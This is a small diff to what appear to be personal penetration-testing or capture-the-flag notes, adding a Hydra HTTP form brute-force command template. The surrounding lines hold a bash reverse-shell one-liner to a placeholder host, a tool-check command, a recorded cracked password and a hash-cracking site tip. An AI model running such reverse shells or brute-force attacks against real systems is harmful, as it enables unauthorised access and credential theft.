@@ -8,6 +8,8 @@ bash -i >& /dev/tcp/<your_ip>/<port> 0>&1
 
 Check if a tool's installed: command -v nmap hydra msfconsole — prints the path if it exists, nothing if it doesn't.
 
+hydra syntax : hydra -l <username> -P <wordlist> <target_ip> http-post-form "<path>:<username_field>=^USER^&<password_field>=^PASS^:<failure_string>"
+
 Password I kept forgetting (redo Hydra if lost): ER28-0652
 
 Use crackstation.net to crack hash passwords.
